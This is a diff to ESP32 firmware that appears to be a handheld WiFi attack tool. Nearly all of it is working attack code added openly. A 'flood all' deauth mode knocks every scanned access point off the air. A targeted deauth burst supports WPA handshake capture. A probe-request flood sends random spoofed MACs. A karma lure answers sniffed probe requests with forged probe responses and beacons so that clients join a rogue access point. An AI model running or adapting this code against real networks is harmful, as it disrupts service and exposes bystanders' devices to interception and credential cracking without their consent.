@@ -29,13 +29,25 @@ typedef struct {
     /* deauth */
     uint8_t bssid[6];
     uint8_t client[6];
-    /* beacon */
+    bool flood_all;    /* deauth every AP in s_targets instead of one bssid */
+    /* beacon / probe */
     int beacon_count;
     char beacon_prefix[16];
 } attack_ctx_t;
 
 static attack_ctx_t s_deauth;
 static attack_ctx_t s_beacon;
+static attack_ctx_t s_probe;
+static attack_ctx_t s_karma;
+
+/* AP list for the "flood all" deauth mode (filled by the caller from a scan). */
+static wifi_deauth_target_t s_targets[ATTACK_MAX_TARGETS];
+static int s_ntargets;
+
+bool wifi_attack_radio_busy(void)
+{
+    return s_deauth.running || s_beacon.running || s_probe.running || s_karma.running;
+}
 
 /* Puts the radio into a raw-TX-capable state: drop any STA link, go promiscuous. */
 static void radio_grab(uint8_t channel)
@@ -93,7 +105,22 @@ static void deauth_task(void *arg)
     uint32_t base = 0;
     while (c->running) {
         uint8_t reason = REASONS[ri++ % (int)sizeof(REASONS)];
-        for (int burst = 0; burst < 64 && c->running; burst++) {
+        if (c->flood_all) {
+            /* sweep every scanned AP: hop to its channel, blast the broadcast address */
+            for (int ti = 0; ti < s_ntargets && c->running; ti++) {
+                const wifi_deauth_target_t *t = &s_targets[ti];
+                if (t->channel >= 1 && t->channel <= 14)
+                    esp_wifi_set_channel(t->channel, WIFI_SECOND_CHAN_NONE);
+                c->channel = t->channel;
+                for (int burst = 0; burst < 8 && c->running; burst++) {
+                    build_mgmt(frame, 0xC0, bcast, t->bssid, t->bssid, reason);
+                    esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), false);
+                    build_mgmt(frame, 0xA0, bcast, t->bssid, t->bssid, reason);
+                    esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), false);
+                    c->frames += 2;
+                }
+            }
+        } else for (int burst = 0; burst < 64 && c->running; burst++) {
             /* AP -> client (kick the client) */
             build_mgmt(frame, 0xC0, c->client, c->bssid, c->bssid, reason);
             esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), false);
@@ -122,7 +149,7 @@ static void deauth_task(void *arg)
 
 bool wifi_attack_deauth_start(const uint8_t bssid[6], uint8_t channel, const uint8_t client[6])
 {
-    if (s_deauth.running || s_beacon.running) return false;
+    if (wifi_attack_radio_busy()) return false;
     memset(&s_deauth, 0, sizeof(s_deauth));
     memcpy(s_deauth.bssid, bssid, 6);
     if (client) memcpy(s_deauth.client, client, 6);
@@ -153,18 +180,60 @@ void wifi_attack_deauth_status(attack_status_t *out)
     out->channel = s_deauth.channel;
 }
 
+bool wifi_attack_deauth_all_start(const wifi_deauth_target_t *targets, int n)
+{
+    if (wifi_attack_radio_busy()) return false;
+    if (n < 1) return false;
+    if (n > ATTACK_MAX_TARGETS) n = ATTACK_MAX_TARGETS;
+    memcpy(s_targets, targets, (size_t)n * sizeof(s_targets[0]));
+    s_ntargets = n;
+    memset(&s_deauth, 0, sizeof(s_deauth));
+    memset(s_deauth.client, 0xFF, 6);
+    s_deauth.flood_all = true;
+    s_deauth.channel = s_targets[0].channel;
+    s_deauth.running = true;
+    if (xTaskCreatePinnedToCore(deauth_task, "deauth", 4096, &s_deauth, 5, &s_deauth.task, 0) != pdPASS) {
+        s_deauth.running = false;
+        return false;
+    }
+    ESP_LOGW(TAG, "deauth flood-all started, %d APs", n);
+    return true;
+}
+
+int wifi_attack_deauth_target_count(void) { return s_deauth.running && s_deauth.flood_all ? s_ntargets : 0; }
+
+void wifi_attack_deauth_burst(const uint8_t bssid[6], const uint8_t client[6], int rounds)
+{
+    /* No radio_grab/release: the caller (handshake capture) already owns monitor
+       mode on the target's channel via the sniffer. Just inject the frames. */
+    const uint8_t bcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+    const uint8_t *dst = client ? client : bcast;
+    bool targeted = memcmp(dst, bcast, 6) != 0;
+    uint8_t frame[26];
+    for (int i = 0; i < rounds; i++) {
+        build_mgmt(frame, 0xC0, dst, bssid, bssid, 7);
+        esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), false);
+        build_mgmt(frame, 0xA0, dst, bssid, bssid, 7);
+        esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), false);
+        if (targeted) {
+            build_mgmt(frame, 0xC0, bssid, dst, bssid, 7);
+            esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), false);
+        }
+    }
+}
+
 /* ---------------- beacon spam ---------------- */
 
-/* 802.11 beacon header up to (and including) the fixed parameters. */
-static int build_beacon(uint8_t *buf, const uint8_t bssid[6], const char *ssid, uint8_t channel)
+/* 802.11 beacon-style frame up to (and including) the fixed parameters.
+   subtype 0x80 = beacon (addr1 broadcast), 0x50 = probe response (addr1 = the
+   requesting station). Same body either way. */
+static int build_beacon_like(uint8_t *buf, uint8_t subtype, const uint8_t da[6],
+                             const uint8_t bssid[6], const char *ssid, uint8_t channel)
 {
     int n = 0;
-    const uint8_t hdr[] = {
-        0x80, 0x00,                         /* beacon */
-        0x00, 0x00,                         /* duration */
-        0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, /* addr1 broadcast */
-    };
-    memcpy(buf + n, hdr, sizeof(hdr)); n += sizeof(hdr);
+    buf[n++] = subtype; buf[n++] = 0x00; /* frame control */
+    buf[n++] = 0x00;    buf[n++] = 0x00; /* duration */
+    memcpy(buf + n, da, 6); n += 6;    /* addr1 destination */
     memcpy(buf + n, bssid, 6); n += 6; /* addr2 source */
     memcpy(buf + n, bssid, 6); n += 6; /* addr3 BSSID */
     buf[n++] = 0x00; buf[n++] = 0x00;  /* seq */
@@ -209,7 +278,8 @@ static void beacon_task(void *arg)
             esp_fill_random(bssid + 1, 4);
             bssid[0] = 0x02; /* locally administered, unicast */
             snprintf(ssid, sizeof(ssid), "%s-%02X%02X", c->beacon_prefix, bssid[4], bssid[5]);
-            int len = build_beacon(frame, bssid, ssid, ch);
+            const uint8_t bcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+            int len = build_beacon_like(frame, 0x80, bcast, bssid, ssid, ch);
             esp_wifi_80211_tx(WIFI_IF_STA, frame, len, false);
             c->frames++;
         }
@@ -229,7 +299,7 @@ static void beacon_task(void *arg)
 
 bool wifi_attack_beacon_start(const char *prefix, int count)
 {
-    if (s_deauth.running || s_beacon.running) return false;
+    if (wifi_attack_radio_busy()) return false;
     if (count < 1) count = 1;
     if (count > ATTACK_MAX_BEACONS) count = ATTACK_MAX_BEACONS;
     memset(&s_beacon, 0, sizeof(s_beacon));
@@ -261,5 +331,231 @@ void wifi_attack_beacon_status(attack_status_t *out)
 }
 
 int wifi_attack_beacon_count(void) { return s_beacon.beacon_count; }
+
+/* ---------------- probe-request flood ---------------- */
+
+/* Common open/captive-portal names clients auto-probe for; the flood asks the air
+   "is <name> here?" from ever-changing MACs, filling scanners with phantom clients. */
+static const char *const PROBE_SSIDS[] = {
+    "FreeWiFi", "Free Airport WiFi", "xfinitywifi", "Starbucks WiFi", "Guest",
+    "McDonalds Free WiFi", "Hotel WiFi", "eduroam", "linksys", "NETGEAR",
+    "default", "AndroidAP", "TP-Link", "dlink", "Public WiFi", "attwifi",
+};
+#define PROBE_SSID_COUNT ((int)(sizeof(PROBE_SSIDS) / sizeof(PROBE_SSIDS[0])))
+
+static int build_probe_req(uint8_t *buf, const uint8_t src[6], const char *ssid)
+{
+    int n = 0;
+    const uint8_t bcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+    buf[n++] = 0x40; buf[n++] = 0x00;  /* probe request */
+    buf[n++] = 0x00; buf[n++] = 0x00;  /* duration */
+    memcpy(buf + n, bcast, 6); n += 6; /* addr1 destination */
+    memcpy(buf + n, src, 6);   n += 6; /* addr2 source */
+    memcpy(buf + n, bcast, 6); n += 6; /* addr3 BSSID */
+    buf[n++] = 0x00; buf[n++] = 0x00;  /* seq */
+    int slen = (int)strlen(ssid);
+    if (slen > 32) slen = 32;
+    buf[n++] = 0x00; buf[n++] = (uint8_t)slen;
+    memcpy(buf + n, ssid, slen); n += slen;
+    const uint8_t rates[] = {0x01, 0x08, 0x82, 0x84, 0x8B, 0x96, 0x24, 0x30, 0x48, 0x6C};
+    memcpy(buf + n, rates, sizeof(rates)); n += sizeof(rates);
+    return n;
+}
+
+static void probe_task(void *arg)
+{
+    auto *c = (attack_ctx_t *)arg;
+    const uint8_t channels[] = {1, 6, 11};
+    int ci = 0;
+    radio_grab(channels[0]);
+
+    uint8_t frame[128];
+    char ssid[33];
+    int64_t t0 = esp_timer_get_time();
+    uint32_t base = 0;
+    while (c->running) {
+        uint8_t ch = channels[ci];
+        esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+        c->channel = ch;
+        for (int i = 0; i < c->beacon_count && c->running; i++) {
+            const char *name;
+            if (i < PROBE_SSID_COUNT) {
+                name = PROBE_SSIDS[i];
+            } else {
+                snprintf(ssid, sizeof(ssid), "%s-%02X", c->beacon_prefix, i);
+                name = ssid;
+            }
+            uint8_t src[6];
+            esp_fill_random(src, 6);
+            src[0] = 0x02; /* locally administered, unicast */
+            int len = build_probe_req(frame, src, name);
+            esp_wifi_80211_tx(WIFI_IF_STA, frame, len, false);
+            c->frames++;
+        }
+        ci = (ci + 1) % (int)sizeof(channels);
+        int64_t dt = esp_timer_get_time() - t0;
+        if (dt >= 1000000) {
+            c->pps = (uint32_t)((uint64_t)(c->frames - base) * 1000000 / dt);
+            base = c->frames;
+            t0 = esp_timer_get_time();
+        }
+        vTaskDelay(pdMS_TO_TICKS(10));
+    }
+    radio_release();
+    c->task = nullptr;
+    vTaskDelete(nullptr);
+}
+
+bool wifi_attack_probe_start(const char *prefix, int count)
+{
+    if (wifi_attack_radio_busy()) return false;
+    if (count < 1) count = PROBE_SSID_COUNT;
+    if (count > ATTACK_MAX_BEACONS) count = ATTACK_MAX_BEACONS;
+    memset(&s_probe, 0, sizeof(s_probe));
+    strncpy(s_probe.beacon_prefix, prefix && prefix[0] ? prefix : "WiFi", sizeof(s_probe.beacon_prefix) - 1);
+    s_probe.beacon_count = count;
+    s_probe.running = true;
+    if (xTaskCreatePinnedToCore(probe_task, "probe", 4096, &s_probe, 5, &s_probe.task, 0) != pdPASS) {
+        s_probe.running = false;
+        return false;
+    }
+    ESP_LOGW(TAG, "probe flood started, %d SSIDs", count);
+    return true;
+}
+
+void wifi_attack_probe_stop(void)
+{
+    s_probe.running = false;
+    while (s_probe.task) vTaskDelay(pdMS_TO_TICKS(10));
+}
+
+bool wifi_attack_probe_running(void) { return s_probe.running; }
+
+void wifi_attack_probe_status(attack_status_t *out)
+{
+    out->running = s_probe.running;
+    out->frames = s_probe.frames;
+    out->pps = s_probe.pps;
+    out->channel = s_probe.channel;
+}
+
+/* ---------------- karma (probe-response lure) ---------------- */
+
+static uint32_t s_karma_seen[24]; /* hashes of distinct SSIDs probed */
+static int s_karma_nseen;
+
+static uint32_t karma_hash(const char *s, int len)
+{
+    uint32_t h = 5381;
+    for (int i = 0; i < len; i++) h = ((h << 5) + h) ^ (uint8_t)s[i];
+    return h;
+}
+
+static void karma_note_ssid(const char *s, int len)
+{
+    uint32_t h = karma_hash(s, len);
+    for (int i = 0; i < s_karma_nseen; i++)
+        if (s_karma_seen[i] == h) return;
+    if (s_karma_nseen < (int)(sizeof(s_karma_seen) / sizeof(s_karma_seen[0])))
+        s_karma_seen[s_karma_nseen++] = h;
+}
+
+static void karma_rx_cb(void *buf, wifi_promiscuous_pkt_type_t type)
+{
+    if (!s_karma.running || type != WIFI_PKT_MGMT) return;
+    auto *p = (wifi_promiscuous_pkt_t *)buf;
+    const uint8_t *f = p->payload;
+    int len = p->rx_ctrl.sig_len;
+    if (len < 28) return;
+    if ((f[0] & 0xFC) != 0x40) return; /* probe request */
+    /* SSID element sits first in a probe request, right after the 24-byte header */
+    if (f[24] != 0x00) return;
+    int slen = f[25];
+    if (slen < 1 || slen > 32 || 26 + slen > len) return;
+    const char *ssid = (const char *)(f + 26);
+    for (int i = 0; i < slen; i++) {
+        char ch = ssid[i];
+        if (ch < 0x20 || ch == 0x7F) return; /* not a printable directed probe */
+    }
+    char sbuf[33];
+    memcpy(sbuf, ssid, slen);
+    sbuf[slen] = 0;
+    karma_note_ssid(sbuf, slen);
+
+    const uint8_t *sta = f + 10; /* requester = addr2 */
+    uint32_t h = karma_hash(sbuf, slen);
+    uint8_t bssid[6] = {0x02, 0x00, (uint8_t)(h >> 24), (uint8_t)(h >> 16), (uint8_t)(h >> 8), (uint8_t)h};
+    const uint8_t bcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+    uint8_t frame[160];
+    int flen = build_beacon_like(frame, 0x50, sta, bssid, sbuf, s_karma.channel); /* probe response */
+    esp_wifi_80211_tx(WIFI_IF_STA, frame, flen, false);
+    flen = build_beacon_like(frame, 0x80, bcast, bssid, sbuf, s_karma.channel);    /* beacon */
+    esp_wifi_80211_tx(WIFI_IF_STA, frame, flen, false);
+    s_karma.frames += 2;
+}
+
+static void karma_task(void *arg)
+{
+    auto *c = (attack_ctx_t *)arg;
+    const uint8_t channels[] = {1, 6, 11};
+    int ci = 0;
+    radio_grab(channels[0]);
+    wifi_promiscuous_filter_t filt = {};
+    filt.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT;
+    esp_wifi_set_promiscuous_filter(&filt);
+    esp_wifi_set_promiscuous_rx_cb(karma_rx_cb);
+
+    int64_t t0 = esp_timer_get_time();
+    uint32_t base = 0;
+    while (c->running) {
+        uint8_t ch = channels[ci];
+        esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+        c->channel = ch;
+        ci = (ci + 1) % (int)sizeof(channels);
+        vTaskDelay(pdMS_TO_TICKS(300));
+        int64_t dt = esp_timer_get_time() - t0;
+        if (dt >= 1000000) {
+            c->pps = (uint32_t)((uint64_t)(c->frames - base) * 1000000 / dt);
+            base = c->frames;
+            t0 = esp_timer_get_time();
+        }
+    }
+    esp_wifi_set_promiscuous_rx_cb(nullptr);
+    radio_release();
+    c->task = nullptr;
+    vTaskDelete(nullptr);
+}
+
+bool wifi_attack_karma_start(void)
+{
+    if (wifi_attack_radio_busy()) return false;
+    memset(&s_karma, 0, sizeof(s_karma));
+    s_karma_nseen = 0;
+    s_karma.running = true;
+    if (xTaskCreatePinnedToCore(karma_task, "karma", 4096, &s_karma, 5, &s_karma.task, 0) != pdPASS) {
+        s_karma.running = false;
+        return false;
+    }
+    ESP_LOGW(TAG, "karma lure running");
+    return true;
+}
+
+void wifi_attack_karma_stop(void)
+{
+    s_karma.running = false;
+    while (s_karma.task) vTaskDelay(pdMS_TO_TICKS(10));
+}
+
+bool wifi_attack_karma_running(void) { return s_karma.running; }
+
+void wifi_attack_karma_status(attack_status_t *out)
+{
+    out->running = s_karma.running;
+    out->frames = s_karma.frames;
+    out->pps = s_karma.pps;
+    out->channel = s_karma.channel;
+}
+
+int wifi_attack_karma_ssids(void) { return s_karma_nseen; }
 
 void wifi_attack_init(void) {}
